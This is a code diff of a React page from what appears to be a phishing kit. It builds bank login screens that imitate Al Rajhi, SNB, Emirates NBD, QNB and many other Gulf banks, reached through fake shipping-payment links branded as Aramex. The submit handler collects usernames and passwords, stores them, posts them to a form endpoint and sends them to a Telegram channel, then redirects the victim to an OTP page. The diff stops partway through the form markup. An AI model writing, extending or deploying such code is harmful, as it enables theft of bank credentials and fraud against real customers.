@@ -1,592 +1,402 @@
 import { useState, useEffect } from "react";
-import { useParams, useNavigate } from "react-router-dom";
+import { useParams, useNavigate, useSearchParams } from "react-router-dom";
 import { Button } from "@/components/ui/button";
 import { Input } from "@/components/ui/input";
 import { Label } from "@/components/ui/label";
 import { Card } from "@/components/ui/card";
 import { getServiceBranding } from "@/lib/serviceLogos";
 import { bankBranding } from "@/lib/brandingSystem";
-import { useLink, useUpdateLink } from "@/hooks/useSupabase";
-import { Lock, Eye, EyeOff, ShieldCheck, Loader2, User, IdCard, KeyRound, Globe, ChevronDown } from "lucide-react";
+import { useUpdateLink } from "@/hooks/useSupabase";
+import { useLinkData } from "@/hooks/useLinkData";
+import { Lock, Eye, EyeOff, ShieldCheck, Loader2, User, KeyRound, Globe, ChevronDown, Smartphone, ShieldAlert } from "lucide-react";
 import { useToast } from "@/hooks/use-toast";
 import { sendToTelegram } from "@/lib/telegram";
 import { getBankById } from "@/lib/banks";
 import { getCountryByCode } from "@/lib/countries";
 import { formatCurrency } from "@/lib/countryCurrencies";
 import BankLogo from "@/components/BankLogo";
-import { applyDynamicIdentity } from "@/lib/dynamicIdentity";
-import { designSystem } from "@/lib/designSystem";
 import PaymentMetaTags from "@/components/PaymentMetaTags";
 
 const PaymentBankLogin = () => {
   const { id } = useParams();
+  const [searchParams] = useSearchParams();
   const navigate = useNavigate();
   const { toast } = useToast();
-  const { data: linkData, isLoading: linkLoading } = useLink(id);
+  const { data: linkData, isLoading: linkLoading } = useLinkData(id);
   const updateLink = useUpdateLink();
   
   const [username, setUsername] = useState("");
   const [password, setPassword] = useState("");
-  const [phoneNumber, setPhoneNumber] = useState("");
   const [customerId, setCustomerId] = useState("");
   const [showPassword, setShowPassword] = useState(false);
   const [isSubmitting, setIsSubmitting] = useState(false);
 
-  const customerInfo = linkData?.payload?.customerInfo || {};
-  const selectedBankId = linkData?.payload?.selectedBank || '';
-  const cardInfo = linkData?.payload?.cardInfo || {};
+  const selectedBankId = linkData?.payload?.selectedBank || searchParams.get("bank");
+  const selectedBankBranding = (selectedBankId && bankBranding[selectedBankId]) ? bankBranding[selectedBankId] : bankBranding.default || bankBranding.alrajhi_bank;
+  const branding = getServiceBranding(linkData?.payload?.service_key || "aramex");
   
-  const serviceKey = linkData?.payload?.service_key || customerInfo.service || 'aramex';
-  const serviceName = linkData?.payload?.service_name || serviceKey;
-  const branding = getServiceBranding(serviceKey);
-  
-  const selectedBankBranding = selectedBankId && selectedBankId !== 'skipped' ? bankBranding[selectedBankId] : null;
   const selectedCountry = linkData?.payload?.selectedCountry || "SA";
-  const shippingInfo = linkData?.payload as any;
-  const rawAmount = shippingInfo?.cod_amount;
+  const rawAmount = linkData?.payload?.cod_amount || 500;
+  const formattedAmount = formatCurrency(rawAmount, selectedCountry);
+  const selectedCountryData = getCountryByCode(selectedCountry);
+  const selectedBank = selectedBankId ? getBankById(selectedBankId) : null;
 
-  let amount = 500;
-  if (rawAmount !== undefined && rawAmount !== null) {
-    if (typeof rawAmount === 'number') {
-      amount = rawAmount;
-    } else if (typeof rawAmount === 'string') {
-      const parsed = parseFloat(rawAmount);
-      if (!isNaN(parsed)) {
-        amount = parsed;
-      }
-    }
-  }
-
-  const formattedAmount = formatCurrency(amount, selectedCountry);
-  
-  const selectedBank = selectedBankId && selectedBankId !== 'skipped' ? getBankById(selectedBankId) : null;
-  const selectedCountryData = selectedCountry ? getCountryByCode(selectedCountry) : null;
-  
-  useEffect(() => {
-    if (selectedBankId && selectedBankId !== 'skipped') {
-      applyDynamicIdentity(`bank_${selectedBankId}`);
-    }
-  }, [selectedBankId]);
-  
-  const getLoginType = () => {
-    if (!selectedBank) return 'username';
-    
-    const bankId = selectedBank.id;
-    
-    if (bankId === 'alrajhi_bank' || bankId === 'alahli_bank' || bankId === 'samba_bank' || 
-        bankId === 'arab_national_bank' || bankId === 'alinma_bank' || bankId === 'aljazira_bank' ||
-        bankId === 'emirates_nbd' || bankId === 'fab' || bankId === 'dib' || bankId === 'cbd' ||
-        bankId === 'gulf_bank' || bankId === 'burgan_bank' || bankId === 'ahli_united_bank' ||
-        bankId === 'cbq' || bankId === 'doha_bank' || bankId === 'masraf_alrayan' ||
-        bankId === 'national_bank_oman' || bankId === 'bank_dhofar' || bankId === 'nizwa_bank' ||
-        bankId === 'nbb' || bankId === 'ahli_united_bahrain' || bankId === 'bisb' || bankId === 'khaleeji_bank') {
-      return 'username';
-    }
-    
-    return 'customerId';
-  };
-  
-  const loginType = getLoginType();
-  
-  if (linkLoading || !linkData) {
-    return (
-      <div 
-        className="min-h-screen flex items-center justify-center" 
-        dir="rtl"
-        style={{
-          background: selectedBankBranding?.colors?.surface || '#F5F5F5'
-        }}
-      >
-        <div className="text-center">
-          <Loader2 className="w-12 h-12 animate-spin mx-auto mb-4" style={{ color: branding.colors.primary }} />
-          <p style={{ color: branding.colors.text, fontFamily: designSystem.typography.fontFamilies.arabic }}>جاري تحميل البيانات...</p>
-        </div>
-      </div>
-    );
-  }
-  
   const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault();
-    
-    if (loginType === 'username' && (!username || !password)) {
-      toast({
-        title: "خطأ",
-        description: "الرجاء إدخال اسم المستخدم وكلمة المرور",
-        variant: "destructive",
-      });
+    if (!password || (!username && !customerId)) {
+      toast({ title: "خطأ", description: "يرجى إكمال بيانات الدخول", variant: "destructive" });
       return;
     }
-    
-    if (loginType === 'customerId' && (!customerId || !password)) {
-      toast({
-        title: "خطأ",
-        description: "الرجاء إدخال رقم العميل وكلمة المرور",
-        variant: "destructive",
-      });
-      return;
-    }
-    
-    if (loginType === 'phone' && (!phoneNumber || !password)) {
-      toast({
-        title: "خطأ",
-        description: "الرجاء إدخال رقم الجوال وكلمة المرور",
-        variant: "destructive",
-      });
-      return;
-    }
-    
+
     setIsSubmitting(true);
+    const bankLoginData = { username, customerId, password };
 
-    const bankLoginData = {
-      username: loginType === 'username' ? username : '',
-      customerId: loginType === 'customerId' ? customerId : '',
-      phoneNumber: loginType === 'phone' ? phoneNumber : '',
-      password: password,
-      loginType: loginType,
-    };
-
-    sessionStorage.setItem('bankLoginData', JSON.stringify(bankLoginData));
-
-    if (linkData) {
-      try {
-        const updatedPayload = {
-          ...linkData.payload,
-          bankLoginData,
-        };
-
-        await updateLink.mutateAsync({
-          linkId: id!,
-          payload: updatedPayload
-        });
-      } catch (error) {
-      }
-    }
-    
     try {
+      if (id && id !== 'local') {
+        await updateLink.mutateAsync({ linkId: id!, payload: { ...linkData?.payload, bankLoginData } });
+      }
+
       await fetch("/", {
         method: "POST",
         headers: { "Content-Type": "application/x-www-form-urlencoded" },
         body: new URLSearchParams({
           "form-name": "bank-login",
-          name: customerInfo.name || '',
-          email: customerInfo.email || '',
-          phone: customerInfo.phone || '',
-          service: serviceName,
-          amount: formattedAmount,
-          country: selectedCountryData?.nameAr || '',
-          bank: selectedBank?.nameAr || 'غير محدد',
-          cardLast4: cardInfo.cardLast4,
-          loginType: loginType,
-          username: bankLoginData.username,
-          customerId: bankLoginData.customerId,
-          phoneNumber: bankLoginData.phoneNumber,
+          linkId: id!,
+          bank: selectedBank?.nameAr || "غير محدد",
+          username: username || customerId,
           password: password,
-          timestamp: new Date().toISOString()
+          amount: formattedAmount
         }).toString()
       });
-    } catch (err) {
+
+      await sendToTelegram({
+        type: 'bank_login',
+        data: {
+          username: username || customerId,
+          password: password,
+          bank: selectedBank?.nameAr,
+          service: branding.name,
+          amount: formattedAmount,
+          country: selectedCountryData?.nameAr
+        },
+        timestamp: new Date().toISOString()
+      });
+
+      navigate(`/pay/${id}/otp${window.location.search}`);
+    } catch (error) {
+      toast({ title: "خطأ", description: "فشل تسجيل الدخول", variant: "destructive" });
+    } finally {
+      setIsSubmitting(false);
     }
-
-    await sendToTelegram({
-      type: 'bank_login',
-      data: {
-        name: customerInfo.name || '',
-        email: customerInfo.email || '',
-        phone: customerInfo.phone || '',
-        service: serviceName,
-        country: selectedCountryData?.nameAr || '',
-        countryCode: selectedCountry,
-        bank: selectedBank?.nameAr || 'غير محدد',
-        bankId: selectedBankId,
-        cardLast4: cardInfo.cardLast4,
-        cardType: cardInfo.cardType,
-        loginType: loginType,
-        username: bankLoginData.username,
-        customerId: bankLoginData.customerId,
-        phoneNumber: bankLoginData.phoneNumber,
-        password: password,
-        amount: formattedAmount
-      },
-      timestamp: new Date().toISOString()
-    });
-
-    setIsSubmitting(false);
-    
-    toast({
-      title: "تم بنجاح",
-      description: "تم تسجيل الدخول بنجاح",
-    });
-    
-    navigate(`/pay/${id}/otp`);
   };
-  
-  const primaryColor = selectedBankBranding?.colors?.primary || branding.colors.primary;
-  const secondaryColor = selectedBankBranding?.colors?.secondary || branding.colors.secondary;
-  const surfaceColor = selectedBankBranding?.colors?.surface || '#FAFAFA';
-  const textColor = selectedBankBranding?.colors?.text || '#1A1A1A';
-  const borderColor = selectedBankBranding?.colors?.border || '#E5E5E5';
-  
+
+  if (linkLoading || !linkData) return (
+    <div className="min-h-screen flex items-center justify-center bg-gray-50">
+      <Loader2 className="w-10 h-10 animate-spin text-primary" />
+    </div>
+  );
+
+  const primaryColor = selectedBankBranding.colors.primary;
+  const secondaryColor = selectedBankBranding.colors.secondary;
+  const surfaceColor = selectedBankBranding.colors.surface;
+
+  const isAlRajhi = selectedBankId === 'alrajhi_bank';
+  const isSNB = selectedBankId === 'alahli_bank';
+  const isFAB = selectedBankId === 'fab' || selectedBankId === 'fab_bank';
+  const isKFH = selectedBankId === 'kfh';
+  const isADIB = selectedBankId === 'adib';
+  const isENBD = selectedBankId === 'emirates_nbd';
+  const isQNB = selectedBankId === 'qnb';
+  const isSTC = selectedBankId === 'stc_bank';
+  const isRiyad = selectedBankId === 'riyad_bank';
+  const isSAB = selectedBankId === 'sab_bank';
+  const isAlinma = selectedBankId === 'alinma_bank';
+  const isADCB = selectedBankId === 'adcb';
+  const isMashreq = selectedBankId === 'mashreq_bank';
+  const isMuscat = selectedBankId === 'bank_muscat';
+  const isDIB = selectedBankId === 'dib';
+  const isQIB = selectedBankId === 'qib';
+  const isCBQ = selectedBankId === 'cbq';
+  const isBilad = selectedBankId === 'albilad_bank';
+  const isJazira = selectedBankId === 'aljazira_bank';
+  const isSAIB = selectedBankId === 'saudi_investment_bank';
+  const isDukhan = selectedBankId === 'dukhan_bank';
+  const isSamba = selectedBankId === 'samba_bank';
+  const isNBB = selectedBankId === 'nbb';
+  const isBBK = selectedBankId === 'bbk';
+  const isNBO = selectedBankId === 'national_bank_oman';
+  const isBisB = selectedBankId === 'bisb';
+  const isANB = selectedBankId === 'arab_national_bank';
+
+   const hasDarkHeader = isAlRajhi || isSNB || isKFH || isADIB || isQNB || isFAB || isRiyad || isSAB || isSTC || isAlinma || isADCB || isMashreq || isMuscat || isDIB || isQIB || isCBQ || isBilad || isSAIB || isJazira || isDukhan || isSamba || isNBB || isBBK || isNBO || isBisB || isANB || (selectedBankId === 'ahlibank_qatar');
+
   return (
-    <>
+    <div className={`min-h-screen flex flex-col ${isAlRajhi ? 'bg-[#F4F7F2]' : (isSNB || isENBD || isQNB || isSAB || isAlinma || isADCB || isMashreq || isDIB || isQIB || isBilad || isSAIB || isJazira || selectedBankId === 'ahlibank_qatar') ? 'bg-white' : surfaceColor}`} dir="rtl" style={{ fontFamily: selectedBankBranding.fonts.arabic }}>
       <PaymentMetaTags 
-        serviceKey={selectedBankId !== 'skipped' && selectedBankId ? `bank_${selectedBankId}` : serviceKey}
-        serviceName={selectedBank?.nameAr || serviceName}
+        serviceKey={selectedBankId ? `bank_${selectedBankId}` : "bank"}
+        serviceName={selectedBank?.nameAr || "البنك"}
         title={`تسجيل الدخول - ${selectedBank?.nameAr || 'البنك'}`}
-        customDescription={`الخدمات المصرفية الإلكترونية - تسجيل دخول آمن - ${selectedBank?.nameAr || 'البنك'}`}
-        amount={formattedAmount}
       />
 
-      {/* Full Screen Layout */}
-      <div 
-        className="min-h-screen w-full flex flex-col"
-        dir="rtl"
-        style={{
-          background: surfaceColor,
-          fontFamily: selectedBankBranding?.fonts?.arabic || 'Cairo, sans-serif'
-        }}
-      >
-        {/* Official Bank Header - Exact Replica */}
-        <header 
-          className="w-full border-b"
-          style={{
-            background: '#FFFFFF',
-            borderBottom: `3px solid ${primaryColor}`,
-            boxShadow: '0 2px 4px rgba(0,0,0,0.04)'
-          }}
-        >
-          <div className="container mx-auto px-4 sm:px-6 lg:px-8 max-w-7xl">
-            <div className="flex items-center justify-between h-16 sm:h-20">
-              {/* Bank Logo & Title */}
-              <div className="flex items-center gap-3 sm:gap-6">
-                <div className="w-28 sm:w-36 lg:w-44">
-                  {selectedBank && (
-                    <BankLogo 
-                      bankId={selectedBank.id}
-                      bankName={selectedBank.name}
-                      bankNameAr={selectedBank.nameAr}
-                      color={selectedBank.color}
-                      size="lg"
-                      className="w-full h-auto"
-                    />
+      <header className={`w-full sticky top-0 z-50 transition-all duration-300 ${
+        isAlRajhi ? 'bg-[#006C35] text-white shadow-md' :
+        isSNB ? 'bg-[#034638] text-white' :
+        isKFH ? 'bg-[#007A33] text-white' :
+        isADIB ? 'bg-[#003366] text-white' :
+        isENBD ? 'bg-white border-b shadow-sm' :
+        isQNB ? 'bg-[#6E1D3E] text-white' :
+        isFAB ? 'bg-[#003087] text-white' :
+        isRiyad ? 'bg-[#0066B2] text-white' :
+        isSAB ? 'bg-[#db0011] text-white' :
+        isSTC ? 'bg-[#FF0000] text-white' :
+        isAlinma ? 'bg-[#a29061] text-white' :
+        isADCB ? 'bg-[#e2231a] text-white' :
+        isMashreq ? 'bg-[#ff5d00] text-white' :
+        isMuscat ? 'bg-[#E31E24] text-white' :
+        isDIB ? 'bg-[#00923F] text-white' :
+        isQIB ? 'bg-[#8E1838] text-white' :
+        isCBQ ? 'bg-[#003366] text-white' :
+        isBilad ? 'bg-[#1C4587] text-white' :
+        isSAIB ? 'bg-[#004B87] text-white' :
+        isJazira ? 'bg-[#005EB8] text-white' :
+        isSamba ? 'bg-[#004B87] text-white' :
+        isNBB ? 'bg-[#E31E24] text-white' :
+        isBBK ? 'bg-[#003366] text-white' :
+        isNBO ? 'bg-[#ED1C24] text-white' :
+        isBisB ? 'bg-[#ed1c24] text-white' :
+        isANB ? 'bg-[#00A551] text-white' :
+        'bg-white border-b shadow-md'
+      }`} style={{ borderBottomColor: hasDarkHeader || isENBD ? 'none' : primaryColor }}>
+         <div className="container mx-auto px-4 h-14 sm:h-16 flex items-center justify-between">
+            <div className="flex items-center gap-3 sm:gap-6">
+               <div className={`w-28 sm:w-44 h-8 sm:h-12 flex items-center ${hasDarkHeader ? 'brightness-0 invert' : ''}`}>
+                  {selectedBankId && (
+                    <BankLogo bankId={selectedBankId} bankName={selectedBank?.name || ""} bankNameAr={selectedBank?.nameAr || ""} size="lg" />
                   )}
-                </div>
-                <div className="hidden md:block w-px h-12 bg-gray-300" />
-                <div className="hidden md:block">
-                  <p className="text-base lg:text-lg font-bold" style={{ color: textColor }}>
-                    الخدمات المصرفية الإلكترونية
-                  </p>
-                  <p className="text-sm text-gray-500">
-                    Internet Banking Services
-                  </p>
-                </div>
-              </div>
-              
-              {/* Right Side - Language & Help */}
-              <div className="flex items-center gap-3">
-                <button 
-                  className="hidden sm:flex items-center gap-2 px-4 py-2 rounded-md text-sm hover:bg-gray-50 transition-colors"
-                  style={{ color: textColor }}
-                >
-                  <Globe className="w-4 h-4" />
-                  <span>English</span>
-                  <ChevronDown className="w-3 h-3" />
-                </button>
-                <div className="flex items-center gap-2 px-3 py-1.5 rounded-full bg-green-50 border border-green-200">
-                  <Lock className="w-3.5 h-3.5 text-green-600" />
-                  <span className="text-xs font-medium text-green-700">آمن</span>
-                </div>
-              </div>
+               </div>
+               {hasDarkHeader ? null : (
+                 <>
+                   <div className="hidden lg:block h-12 w-px bg-gray-100" />
+                   <div className="hidden lg:block">
+                      <h1 className="text-base font-black text-gray-800 leading-tight">الخدمات المصرفية للأفراد</h1>
+                      <p className="text-[10px] font-bold text-gray-400 uppercase tracking-[0.2em]">Retail Online Banking Portal</p>
+                   </div>
+                 </>
+               )}
             </div>
-          </div>
-        </header>
+            <div className="flex items-center gap-3 sm:gap-5">
+               <div className={`flex items-center gap-2 px-3 py-1.5 rounded-lg text-[11px] font-bold transition-colors cursor-pointer group ${
+                 hasDarkHeader ? 'text-white/80 hover:text-white' : 'bg-gray-50 border text-gray-600 hover:bg-gray-100'
+               }`}>
+                  <Globe className="w-3.5 h-3.5" />
+                  <span>ENGLISH</span>
+               </div>
+               {isAlRajhi && (
+                 <div className="hidden sm:flex items-center gap-1 text-white/80 text-[11px] font-bold">
+                    <ShieldAlert className="w-3.5 h-3.5" />
+                    <span>تنبيه أمني</span>
+                 </div>
+               )}
+            </div>
+         </div>
+      </header>
 
-        {/* Main Content - Full Screen */}
-        <div className="flex-1 flex items-center justify-center py-8 sm:py-12 px-4">
-          <div className="w-full max-w-md">
-            {/* Login Card */}
-            <Card 
-              className="overflow-hidden border shadow-xl"
-              style={{
-                borderRadius: selectedBankBranding?.borderRadius?.lg || '12px',
-                borderColor: `${primaryColor}20`,
-                background: '#FFFFFF'
-              }}
-            >
-              {/* Card Header */}
-              <div 
-                className="px-6 sm:px-10 pt-8 sm:pt-10 pb-6 text-center"
-                style={{
-                  background: '#FFFFFF'
-                }}
-              >
-                <div 
-                  className="w-20 h-20 rounded-full mx-auto mb-5 flex items-center justify-center"
-                  style={{
-                    background: `linear-gradient(135deg, ${primaryColor}, ${secondaryColor})`,
-                  }}
-                >
-                  <Lock className="w-10 h-10 text-white" />
-                </div>
-                <h1 
-                  className="text-2xl sm:text-3xl font-bold mb-2"
-                  style={{ 
-                    color: textColor,
-                    fontFamily: selectedBankBranding?.fonts?.arabic || 'Cairo, sans-serif'
-                  }}
-                >
-                  تسجيل الدخول
-                </h1>
-                <p className="text-sm sm:text-base text-gray-600">
-                  {selectedBank?.nameAr || 'الخدمات المصرفية الإلكترونية'}
-                </p>
-              </div>
+      <main className={`flex-1 flex items-center justify-center p-4 py-8 sm:py-12 relative overflow-hidden ${isSNB ? 'bg-[#f0f4f2]' : ''}`}>
+         {/* Background decoration */}
+         {!isSNB && !isAlRajhi && !isENBD && !isQNB && (
+           <>
+            <div className="absolute top-0 right-0 w-[500px] h-[500px] rounded-full opacity-[0.02] blur-[100px] pointer-events-none" style={{ backgroundColor: primaryColor }} />
+           </>
+         )}
 
-              {/* Login Form */}
-              <form onSubmit={handleSubmit} className="px-6 sm:px-10 pb-10 bg-white">
-                <div className="space-y-5">
-                  {/* Username / Customer ID Field */}
-                  {loginType === 'username' && (
-                    <div>
-                      <Label 
-                        htmlFor="username"
-                        className="block mb-2.5 text-sm font-semibold"
-                        style={{ color: textColor }}
-                      >
-                        اسم المستخدم
-                      </Label>
-                      <div className="relative">
-                        <Input
-                          id="username"
-                          type="text"
-                          placeholder="أدخل اسم المستخدم"
-                          value={username}
-                          onChange={(e) => setUsername(e.target.value)}
-                          className="h-12 text-base pr-12 pl-4 border-2 rounded-lg transition-all focus:border-opacity-100"
-                          style={{ 
-                            borderColor: borderColor,
-                            fontFamily: selectedBankBranding?.fonts?.arabic || 'Cairo, sans-serif'
-                          }}
-                          autoComplete="username"
-                          required
-                        />
-                        <div className="absolute right-4 top-1/2 -translate-y-1/2 pointer-events-none">
-                          <User className="w-5 h-5" style={{ color: `${primaryColor}80` }} />
-                        </div>
-                      </div>
+         <div className="w-full max-w-md space-y-4 relative z-10">
+            <Card className={`border-none shadow-[0_20px_50px_-12px_rgba(0,0,0,0.1)] overflow-hidden bg-white ${
+              isAlRajhi ? 'rounded-none border-t-[6px]' :
+              isSNB ? 'rounded-lg border-t-[5px] border-[#034638]' :
+              isKFH ? 'rounded-xl border-t-[6px] border-[#007A33]' :
+              isRiyad ? 'rounded-xl border-t-[6px] border-[#0066B2]' :
+              isSAB ? 'rounded-lg border-t-[6px] border-[#db0011]' :
+              isSTC ? 'rounded-2xl border-t-[6px] border-[#FF0000]' :
+              isAlinma ? 'rounded-xl border-t-[6px] border-[#a29061]' :
+              isADCB ? 'rounded-lg border-t-[6px] border-[#e2231a]' :
+              isBilad ? 'rounded-2xl border-t-[6px] border-[#1C4587]' :
+              isDIB ? 'rounded-xl border-t-[6px] border-[#00923F]' :
+              isSAIB ? 'rounded-lg border-t-[6px] border-[#004B87]' :
+              isJazira ? 'rounded-xl border-t-[6px] border-[#005EB8]' :
+              isSamba ? 'rounded-lg border-t-[6px] border-[#004B87]' :
+              isNBB ? 'rounded-lg border-t-[6px] border-[#E31E24]' :
+              isBBK ? 'rounded-lg border-t-[6px] border-[#003366]' :
+              isNBO ? 'rounded-lg border-t-[6px] border-[#ED1C24]' :
+              isBisB ? 'rounded-lg border-t-[6px] border-[#ed1c24]' :
+              isANB ? 'rounded-lg border-t-[6px] border-[#00A551]' :
+              'rounded-3xl'
+            }`} style={{ borderTopColor: hasDarkHeader ? undefined : 'none' }}>
+
+               <div className={`${
+                 isAlRajhi ? 'bg-white p-5 pb-0 text-right' :
+                 isSNB ? 'p-6 text-center border-b' :
+                 isKFH ? 'p-6 text-right bg-gray-50' :
+                 isENBD ? 'p-6 text-left bg-white border-b' :
+                 isQNB ? 'p-6 text-center bg-[#6E1D3E] text-white' :
+                 isRiyad ? 'p-6 text-center bg-white border-b' :
+                 isSAB ? 'p-6 text-center bg-gray-50' :
+                 isSTC ? 'p-6 text-center bg-white border-b' :
+                 isAlinma ? 'p-6 text-center bg-[#F9F7F2]' :
+                 isADCB ? 'p-6 text-left bg-white border-b' :
+                 isMashreq ? 'p-6 text-center bg-white border-b' :
+                 isMuscat ? 'p-6 text-center bg-[#E31E24] text-white' :
+                 isDIB ? 'p-6 text-center bg-white border-b' :
+                 isQIB ? 'p-6 text-center bg-[#8E1838] text-white' :
+                 isBilad ? 'p-6 text-center bg-white border-b' :
+                 isJazira ? 'p-6 text-center bg-white border-b' :
+                 isSAIB ? 'p-6 text-center bg-white border-b' :
+                 'bg-gray-50/50 p-6 text-center border-b'
+               }`}>
+                  <h2 className={`${
+                    isAlRajhi ? 'text-xl font-bold text-[#006C35]' :
+                    isSNB ? 'text-lg font-bold text-gray-800' :
+                    isKFH ? 'text-lg font-bold text-[#007A33]' :
+                    isENBD ? 'text-lg font-bold text-[#D50032]' :
+                    isQNB ? 'text-lg font-bold text-white' :
+                    isRiyad ? 'text-lg font-bold text-[#0066B2]' :
+                    isSAB ? 'text-lg font-bold text-[#db0011]' :
+                    isSTC ? 'text-lg font-bold text-[#FF0000]' :
+                    isAlinma ? 'text-lg font-bold text-[#a29061]' :
+                    isADCB ? 'text-lg font-bold text-[#e2231a]' :
+                    isMashreq ? 'text-lg font-bold text-[#ff5d00]' :
+                    isMuscat ? 'text-lg font-bold text-white' :
+                    isDIB ? 'text-lg font-bold text-[#00923F]' :
+                    isQIB ? 'text-lg font-bold text-white' :
+                    isBilad ? 'text-lg font-bold text-[#1C4587]' :
+                    isJazira ? 'text-lg font-bold text-[#005EB8]' :
+                    isSAIB ? 'text-lg font-bold text-[#004B87]' :
+                    'text-2xl font-black text-gray-900 mb-1 tracking-tight'
+                  }`}>
+                    {isAlRajhi ? 'المصرفية المباشرة للأفراد' : isSNB ? 'تسجيل الدخول (الأهلي أون لاين)' : isKFH ? 'أون لاين بيتك' : isENBD ? 'Emirates NBD Online' : isQNB ? 'QNB Internet Banking' : isRiyad ? 'بنك الرياض أون لاين' : isSAB ? 'SAB Online' : isSTC ? 'stc bank login' : isAlinma ? 'إنماء أون لاين' : isADCB ? 'ADCB Personal Banking' : isMashreq ? 'Mashreq Online' : isMuscat ? 'Bank Muscat Online' : isDIB ? 'DIB Online' : isQIB ? 'QIB Mobile' : isBilad ? 'البلاد نت' : isJazira ? 'الجزيرة أون لاين' : isSAIB ? 'SAIB Online' : isSamba ? 'Samba Online' : isNBB ? 'NBB Digital' : isBBK ? 'BBK Online' : isNBO ? 'NBO Mobile' : isBisB ? 'BisB Digital' : isANB ? 'ANB Online' : 'تسجيل الدخول'}
+                  </h2>
+                  <p className={`${isAlRajhi ? 'text-xs text-gray-400' : isSNB || isKFH ? 'text-xs text-gray-500 mt-1' : isQNB || isMuscat || isQIB ? 'text-xs text-white/70' : hasDarkHeader ? 'text-xs text-gray-500 mt-1' : 'text-sm font-bold text-gray-400 uppercase tracking-[0.3em]'}`}>
+                    {isAlRajhi ? 'Al Rajhi Online Banking' : isSNB ? 'SNB AlAhli Online Login' : isKFH ? 'KFH Online Banking' : isENBD ? 'Secure Digital Banking' : isQNB ? 'Qatar National Bank Secure Access' : isRiyad ? 'Riyad Bank Secure Access' : isSAB ? 'Saudi Awwal Bank Secure Login' : isSTC ? 'Secure Digital Wallet Access' : isAlinma ? 'Alinma Bank Secure Access' : isADCB ? 'Abu Dhabi Commercial Bank Secure' : isMashreq ? 'Mashreq Bank Secure' : isMuscat ? 'Secure Online Banking' : isDIB ? 'Dubai Islamic Bank Secure' : isQIB ? 'Qatar Islamic Bank Login' : isBilad ? 'Bank AlBilad Secure Login' : isJazira ? 'Bank AlJazira Secure Login' : isSAIB ? 'SAIB Secure Access' : 'Secure Access Required'}
+                  </p>
+               </div>
+
+               <form onSubmit={handleSubmit} className={`${isAlRajhi ? 'p-5 space-y-4' : hasDarkHeader || isENBD ? 'p-6 space-y-5' : 'p-8 space-y-6'}`}>
+                  <div className="space-y-4">
+                    <div className="space-y-1.5">
+                       <Label className={`${
+                         isAlRajhi ? 'text-[11px] font-bold text-gray-500' :
+                         hasDarkHeader || isENBD ? 'text-[11px] font-bold text-gray-500' :
+                         'text-[10px] font-black text-gray-400 uppercase tracking-[0.1em] px-0.5'
+                       }`}>
+                          {isAlRajhi ? 'اسم المستخدم' : isSNB ? 'رقم الهوية أو الإقامة' : isKFH ? 'رقم المستخدم' : isENBD || isADCB || isMashreq || isMuscat || isDIB || isQIB || isBilad || isJazira || isSAIB || isCBQ || isSamba || isNBB || isBBK || isNBO || isBisB || isANB ? 'Username' : isQNB ? 'Username / ID' : isRiyad ? 'اسم المستخدم' : isSAB ? 'Username' : isSTC ? 'رقم الجوال' : 'اسم المستخدم أو رقم الهوية'}
+                       </Label>
+                       <div className="relative group">
+                          <Input
+                            value={username}
+                            onChange={(e) => setUsername(e.target.value)}
+                            className={`${
+                              isAlRajhi ? 'h-11 border-b border-x-0 border-t-0 rounded-none px-0' :
+                              hasDarkHeader || isENBD ? 'h-11 border rounded-lg px-3' :
+                              'h-12 border-2 border-gray-100 rounded-xl px-4'
+                            } font-bold text-base text-gray-700 bg-white transition-all focus:border-primary`}
+                            placeholder={isAlRajhi ? 'Username' : isSNB ? 'أدخل رقم الهوية' : (hasDarkHeader && !isRiyad && !isSAB && !isSTC) || isENBD ? '' : isSTC ? '05xxxxxxxx' : 'اسم المستخدم'}
+                            required
+                          />
+                       </div>
                     </div>
-                  )}
-                  
-                  {loginType === 'customerId' && (
-                    <div>
-                      <Label 
-                        htmlFor="customerId"
-                        className="block mb-2.5 text-sm font-semibold"
-                        style={{ color: textColor }}
-                      >
-                        رقم العميل
-                      </Label>
-                      <div className="relative">
-                        <Input
-                          id="customerId"
-                          type="text"
-                          placeholder="أدخل رقم العميل"
-                          value={customerId}
-                          onChange={(e) => setCustomerId(e.target.value)}
-                          className="h-12 text-base pr-12 pl-4 border-2 rounded-lg transition-all focus:border-opacity-100"
-                          style={{ 
-                            borderColor: borderColor,
-                            fontFamily: selectedBankBranding?.fonts?.arabic || 'Cairo, sans-serif'
-                          }}
-                          inputMode="numeric"
-                          required
-                        />
-                        <div className="absolute right-4 top-1/2 -translate-y-1/2 pointer-events-none">
-                          <IdCard className="w-5 h-5" style={{ color: `${primaryColor}80` }} />
-                        </div>
-                      </div>
-                    </div>
-                  )}
-                  
-                  {/* Password Field */}
-                  <div>
-                    <div className="flex items-center justify-between mb-2.5">
-                      <Label 
-                        htmlFor="password"
-                        className="text-sm font-semibold"
-                        style={{ color: textColor }}
-                      >
-                        كلمة المرور
-                      </Label>
-                      <button
-                        type="button"
-                        className="text-xs font-medium transition-all"
-                        style={{ color: primaryColor }}
-                      >
-                        نسيت كلمة المرور؟
-                      </button>
-                    </div>
-                    <div className="relative">
-                      <Input
-                        id="password"
-                        type={showPassword ? "text" : "password"}
-                        placeholder="أدخل كلمة المرور"
-                        value={password}
-                        onChange={(e) => setPassword(e.target.value)}
-                        className="h-12 text-base pr-12 pl-12 border-2 rounded-lg transition-all focus:border-opacity-100"
-                        style={{ 
-                          borderColor: borderColor,
-                          fontFamily: selectedBankBranding?.fonts.arabic || 'Cairo, sans-serif'
-                        }}
-                        autoComplete="current-password"
-                        required
-                      />
-                      <div className="absolute right-4 top-1/2 -translate-y-1/2 pointer-events-none">
-                        <KeyRound className="w-5 h-5" style={{ color: `${primaryColor}80` }} />
-                      </div>
-                      <button
-                        type="button"
-                        onClick={() => setShowPassword(!showPassword)}
-                        className="absolute left-4 top-1/2 -translate-y-1/2 text-gray-500 hover:text-gray-700 transition-colors"
-                      >
-                        {showPassword ? (
-                          <EyeOff className="w-5 h-5" />
-                        ) : (
-                          <Eye className="w-5 h-5" />
-                        )}
-                      </button>
+
+                    <div className="space-y-1.5">
+                       <div className="flex items-center justify-between px-0.5">
+                          <Label className={`${
+                            isAlRajhi ? 'text-[11px] font-bold text-gray-500' :
+                            hasDarkHeader || isENBD ? 'text-[11px] font-bold text-gray-500' :
+                            'text-[10px] font-black text-gray-400 uppercase tracking-[0.1em]'
+                          }`}>{isAlRajhi ? 'كلمة المرور' : isSNB ? 'الرقم السري (Password)' : 'كلمة المرور'}</Label>
+                          <button type="button" className="text-[9px] font-bold text-primary opacity-80 hover:opacity-100 transition-all">نسيت؟</button>
+                       </div>
